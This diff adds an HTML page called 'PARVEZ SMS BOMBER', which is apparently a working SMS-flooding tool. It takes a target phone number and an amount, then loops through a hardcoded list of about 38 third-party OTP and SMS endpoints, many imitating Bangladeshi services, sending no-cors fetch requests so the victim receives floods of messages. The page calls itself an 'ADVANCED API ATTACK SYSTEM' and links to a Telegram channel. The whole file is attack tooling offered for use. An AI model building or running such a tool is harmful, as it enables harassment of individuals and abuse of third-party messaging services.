@@ -1,0 +1,429 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>PARVEZ SMS BOMBER | @all_in_one_63</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        /* Cyberpunk/Hacker Style - THEME: ELECTRIC CYAN (CLEAR) */
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Courier New', 'Segoe UI', monospace;
+        }
+        
+        body {
+            background: #050505;
+            color: #00e5ff; /* Cyan/Clear Color */
+            min-height: 100vh;
+            overflow-x: hidden;
+            position: relative;
+            background-image: 
+                radial-gradient(circle at 10% 20%, rgba(0, 40, 50, 0.2) 0%, transparent 20%),
+                radial-gradient(circle at 90% 80%, rgba(0, 20, 50, 0.2) 0%, transparent 20%);
+        }
+        
+        /* Matrix Rain Effect - Blue/Cyan */
+        #matrix {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            z-index: -1;
+            opacity: 0.15;
+            pointer-events: none;
+        }
+        
+        /* Cyber Grid Background */
+        .cyber-grid {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background-image: 
+                linear-gradient(rgba(0, 229, 255, 0.05) 1px, transparent 1px),
+                linear-gradient(90deg, rgba(0, 229, 255, 0.05) 1px, transparent 1px);
+            background-size: 50px 50px;
+            z-index: -1;
+            opacity: 0.3;
+        }
+        
+        /* Main Container */
+        .container {
+            max-width: 1200px;
+            margin: 0 auto;
+            background: rgba(5, 10, 15, 0.85);
+            padding: 30px;
+            border: 2px solid #00e5ff;
+            box-shadow: 0 0 30px rgba(0, 229, 255, 0.2);
+            position: relative;
+            overflow: hidden;
+            margin-top: 20px;
+            margin-bottom: 20px;
+        }
+        
+        .header {
+            text-align: center;
+            margin-bottom: 40px;
+            border-bottom: 2px solid #00e5ff;
+            padding-bottom: 20px;
+        }
+        
+        .header h1 {
+            font-size: 3.5rem;
+            color: #00e5ff;
+            text-shadow: 0 0 10px #00e5ff, 0 0 20px #00e5ff;
+            letter-spacing: 3px;
+            text-transform: uppercase;
+            animation: textGlow 2s ease-in-out infinite alternate;
+        }
+
+        @keyframes textGlow {
+            from { text-shadow: 0 0 10px #00e5ff; }
+            to { text-shadow: 0 0 20px #00e5ff, 0 0 40px #00e5ff; }
+        }
+        
+        /* Inputs */
+        .input-group label {
+            color: #00e5ff;
+            font-weight: bold;
+            margin-bottom: 10px;
+            display: block;
+        }
+
+        .input-group input {
+            width: 100%;
+            padding: 15px 20px;
+            border: 2px solid #008899;
+            background: rgba(0, 20, 30, 0.8);
+            color: #ffffff;
+            font-size: 18px;
+            outline: none;
+            transition: all 0.3s;
+        }
+        
+        .input-group input:focus {
+            border-color: #00e5ff;
+            box-shadow: 0 0 20px rgba(0, 229, 255, 0.4);
+        }
+
+        /* Buttons */
+        .button-container {
+            display: flex;
+            gap: 20px;
+            margin-top: 30px;
+            flex-wrap: wrap;
+        }
+
+        .btn {
+            flex: 1;
+            padding: 20px;
+            font-size: 18px;
+            font-weight: bold;
+            cursor: pointer;
+            text-transform: uppercase;
+            background: transparent;
+            color: #00e5ff;
+            border: 2px solid #00e5ff;
+            box-shadow: 0 0 15px rgba(0, 229, 255, 0.2);
+            transition: 0.3s;
+        }
+
+        .btn:hover {
+            background: rgba(0, 229, 255, 0.2);
+            box-shadow: 0 0 30px rgba(0, 229, 255, 0.5);
+            transform: translateY(-3px);
+        }
+
+        #stopBtn {
+            border-color: #ff3333;
+            color: #ff3333;
+            box-shadow: 0 0 15px rgba(255, 51, 51, 0.2);
+        }
+        
+        #stopBtn:hover {
+            background: rgba(255, 51, 51, 0.2);
+            box-shadow: 0 0 30px rgba(255, 51, 51, 0.5);
+        }
+
+        /* Logs */
+        .logs-container {
+            background: rgba(0, 0, 0, 0.8);
+            border: 1px solid #00e5ff;
+            height: 250px;
+            overflow-y: auto;
+            padding: 15px;
+            margin-top: 30px;
+            font-size: 14px;
+        }
+
+        .log { margin-bottom: 5px; border-left: 3px solid #00e5ff; padding-left: 10px; }
+        .log.success { color: #00e5ff; border-color: #00e5ff; }
+        .log.error { color: #ff3333; border-color: #ff3333; }
+        .log.info { color: #ffffff; border-color: #ffffff; }
+
+        /* Stats */
+        .stats-container {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(200px, 1fr));
+            gap: 20px;
+            margin-top: 30px;
+        }
+        
+        .stat-card {
+            background: rgba(0, 20, 30, 0.6);
+            border: 1px solid #00e5ff;
+            padding: 20px;
+            text-align: center;
+        }
+        
+        .stat-value { font-size: 2.5rem; color: #ffffff; font-weight: bold; }
+        .stat-label { color: #00e5ff; font-size: 0.9rem; margin-top: 5px; }
+
+        /* Telegram Btn */
+        .telegram-btn {
+            position: fixed;
+            bottom: 30px;
+            right: 30px;
+            background: linear-gradient(45deg, #0088cc, #34b7f1);
+            width: 60px; height: 60px;
+            border-radius: 50%;
+            display: flex; align-items: center; justify-content: center;
+            color: white; font-size: 30px;
+            text-decoration: none;
+            box-shadow: 0 0 20px rgba(52, 183, 241, 0.6);
+            animation: pulse 2s infinite;
+            z-index: 100;
+        }
+        
+        @keyframes pulse {
+            0% { transform: scale(1); }
+            50% { transform: scale(1.1); }
+            100% { transform: scale(1); }
+        }
+
+        /* Responsive */
+        @media (max-width: 600px) {
+            .header h1 { font-size: 2rem; }
+            .button-container { flex-direction: column; }
+        }
+    </style>
+</head>
+<body>
+
+    <!-- Funny Song Audio (Hidden) -->
+    <!-- Using a copyright-free funny background loop -->
+    <audio id="funnySong" loop>
+        <source src="https://www.myinstants.com/media/sounds/funny-song.mp3" type="audio/mpeg">
+    </audio>
+
+    <canvas id="matrix"></canvas>
+    <div class="cyber-grid"></div>
+
+    <div class="container">
+        <div class="header">
+            <h1>PARVEZ BOMBER</h1>
+            <p>ADVANCED API ATTACK SYSTEM</p>
+            <p style="font-size: 12px; color: #fff;">CLICK ANYWHERE TO ACTIVATE SOUND</p>
+        </div>
+
+        <div class="input-group">
+            <label><i class="fas fa-mobile-alt"></i> TARGET NUMBER (01xxxxxxxxx)</label>
+            <input type="text" id="phoneNumber" placeholder="Ex: 01712345678" maxlength="11">
+        </div>
+
+        <div class="input-group" style="margin-top: 20px;">
+            <label><i class="fas fa-layer-group"></i> AMOUNT</label>
+            <input type="number" id="count" value="10" min="1" max="500">
+        </div>
+
+        <div class="button-container">
+            <button class="btn" id="startBtn" onclick="startBombing()">
+                <i class="fas fa-play"></i> START ATTACK
+            </button>
+            <button class="btn" id="stopBtn" onclick="stopBombing()" disabled>
+                <i class="fas fa-stop"></i> STOP
+            </button>
+        </div>
+
+        <div class="stats-container">
+            <div class="stat-card">
+                <div class="stat-value" id="sentCount">0</div>
+                <div class="stat-label">SENT</div>
+            </div>
+            <div class="stat-card">
+                <div class="stat-value" id="successCount">0</div>
+                <div class="stat-label">HITS</div>
+            </div>
+            <div class="stat-card">
+                <div class="stat-value" id="errorCount">0</div>
+                <div class="stat-label">FAILED</div>
+            </div>
+        </div>
+
+        <div class="logs-container" id="logs">
+            <div class="log info">> SYSTEM READY...</div>
+            <div class="log info">> WAITING FOR TARGET...</div>
+        </div>
+    </div>
+
+    <a href="https://t.me/all_in_one_63" target="_blank" class="telegram-btn">
+        <i class="fab fa-telegram-plane"></i>
+    </a>
+
+    <script>
+        // === FUNNY SONG LOGIC ===
+        let soundActive = false;
+        document.body.addEventListener('click', function() {
+            if (!soundActive) {
+                const audio = document.getElementById('funnySong');
+                audio.volume = 0.5;
+                audio.play().catch(e => console.log("Audio waiting for interaction"));
+                soundActive = true;
+            }
+        });
+
+        // === MATRIX EFFECT ===
+        const canvas = document.getElementById('matrix');
+        const ctx = canvas.getContext('2d');
+        canvas.width = window.innerWidth;
+        canvas.height = window.innerHeight;
+        const chars = "01010100101010111";
+        const drops = Array(Math.floor(canvas.width / 15)).fill(1);
+        
+        function drawMatrix() {
+            ctx.fillStyle = 'rgba(0, 0, 0, 0.05)';
+            ctx.fillRect(0, 0, canvas.width, canvas.height);
+            ctx.fillStyle = '#00e5ff'; // Cyan Color
+            ctx.font = '15px monospace';
+            drops.forEach((y, i) => {
+                const text = chars[Math.floor(Math.random() * chars.length)];
+                ctx.fillText(text, i * 15, y * 15);
+                if (y * 15 > canvas.height && Math.random() > 0.975) drops[i] = 0;
+                drops[i]++;
+            });
+        }
+        setInterval(drawMatrix, 50);
+
+        // === BOMBER LOGIC ===
+        let isRunning = false;
+        let sent = 0, success = 0, error = 0;
+        
+        // CONVERTED API LIST (GET METHOD)
+        const apiList = [
+            "https://bj-x-coder.top/bo_m_ber.php?phone=xxx&amount=1",
+            "https://rootcypher.ct.ws/api.php?phone=xxx",
+            "http://14.128.14.32/~riadmodz/sms.php?key=BCS-H9T6QSAEF8&number=xxx",
+            "https://cybernetrokona.com/sms/nbkash-ra.php?phone=xxx",
+            "https://cybernetrokona.com/sms/nesco.php?phone=xxx",
+            "https://cybernetrokona.com/sms/niloyhero.php?phone=xxx",
+            "https://cybernetrokona.com/sms/obhai.php?phone=xxx",
+            "https://cybernetrokona.com/sms/ousodhpotro.php?phone=xxx",
+            "https://cybernetrokona.com/sms/paperfly.php?phone=xxx",
+            "https://cybernetrokona.com/sms/pathao.php?phone=xxx",
+            "https://cybernetrokona.com/sms/portpos.php?phone=xxx",
+            "https://cybernetrokona.com/sms/pravanahelth.php?phone=xxx",
+            "https://cybernetrokona.com/sms/qcom.php?phone=xxx",
+            "https://cybernetrokona.com/sms/quizgiri.php?phone=xxx",
+            "https://cybernetrokona.com/sms/quiztime.php?phone=xxx",
+            "https://cybernetrokona.com/sms/redpay.php?phone=xxx",
+            "https://cybernetrokona.com/sms/redx.php?phone=xxx",
+            "https://cybernetrokona.com/sms/redx2.php?phone=xxx",
+            "https://cybernetrokona.com/sms/reseller-circel.php?phone=xxx",
+            "https://cybernetrokona.com/sms/robi-ivr-dorstep.php?phone=xxx",
+            "https://cybernetrokona.com/sms/robi-myoffer.php?phone=xxx",
+            "https://cybernetrokona.com/sms/robi-sim.php?phone=xxx",
+            "https://cybernetrokona.com/sms/robi-web.php?phone=xxx",
+            "https://cybernetrokona.com/sms/runcash.php?phone=xxx",
+            "https://cybernetrokona.com/sms/sadhin.php?phone=xxx",
+            "https://cybernetrokona.com/sms/sajgoj.php?phone=xxx",
+            "https://cybernetrokona.com/sms/sikho.php?phone=xxx",
+            "https://cybernetrokona.com/sms/sundarban.php?phone=xxx",
+            "https://cybernetrokona.com/sms/tap.php?phone=xxx",
+            "https://cybernetrokona.com/sms/talikhata.php?phone=xxx",
+            "https://cybernetrokona.com/sms/thebodyshop.php?phone=xxx",
+            "https://cybernetrokona.com/sms/tota.php?phone=xxx",
+            "https://cybernetrokona.com/sms/toybox.php?phone=xxx",
+            "https://cybernetrokona.com/sms/trusty.php?phone=xxx",
+            "https://cybernetrokona.com/sms/win2gain.php?phone=xxx",
+            "https://api.kamrulbd.site/SonyRang.php?msisdn=xxx",
+            "https://api.kamrulbd.site/Redx.php?msisdn=xxx",
+            "https://api.kamrulbd.site/Quizgiri.php?msisdn=xxx"
+        ];
+
+        function log(msg, type = 'info') {
+            const logs = document.getElementById('logs');
+            const div = document.createElement('div');
+            div.className = `log ${type}`;
+            div.innerText = `> ${msg}`;
+            logs.appendChild(div);
+            logs.scrollTop = logs.scrollHeight;
+        }
+
+        async function startBombing() {
+            const number = document.getElementById('phoneNumber').value;
+            const count = parseInt(document.getElementById('count').value);
+
+            if (number.length < 11) {
+                log("INVALID NUMBER!", "error");
+                return;
+            }
+
+            isRunning = true;
+            document.getElementById('startBtn').disabled = true;
+            document.getElementById('stopBtn').disabled = false;
+            
+            // Reset stats if starting fresh
+            if(sent >= count) { sent=0; success=0; error=0; }
+
+            log(`ATTACK STARTED ON: ${number}`, "success");
+
+            // Main Loop
+            for (let i = 0; i < count; i++) {
+                if (!isRunning) break;
+
+                // Pick random API
+                const randomApi = apiList[Math.floor(Math.random() * apiList.length)];
+                
+                // Replace placeholder 'xxx' with actual number
+                const targetUrl = randomApi.replace('xxx', number);
+
+                // Send Request (Using no-cors to bypass browser security for GET requests)
+                try {
+                    await fetch(targetUrl, { mode: 'no-cors' });
+                    success++;
+                    log(`HIT SENT via API ${Math.floor(Math.random() * 100)}`, "success");
+                } catch (e) {
+                    error++;
+                    log(`FAILED request`, "error");
+                }
+
+                sent++;
+                updateStats();
+                
+                // Small delay to prevent browser crash
+                await new Promise(r => setTimeout(r, 50)); 
+            }
+
+            stopBombing();
+        }
+
+        function stopBombing() {
+            isRunning = false;
+            document.getElementById('startBtn').disabled = false;
+            document.getElementById('stopBtn').disabled = true;
+            log("ATTACK STOPPED / FINISHED", "info");
+        }
+
+        function updateStats() {
+            document.getElementById('sentCount').innerText = sent;
+            document.getElementById('successCount').innerText = success;
+            document.getElementById('errorCount').innerText = error;
+        }
+    </script>
+</body>
+</html>
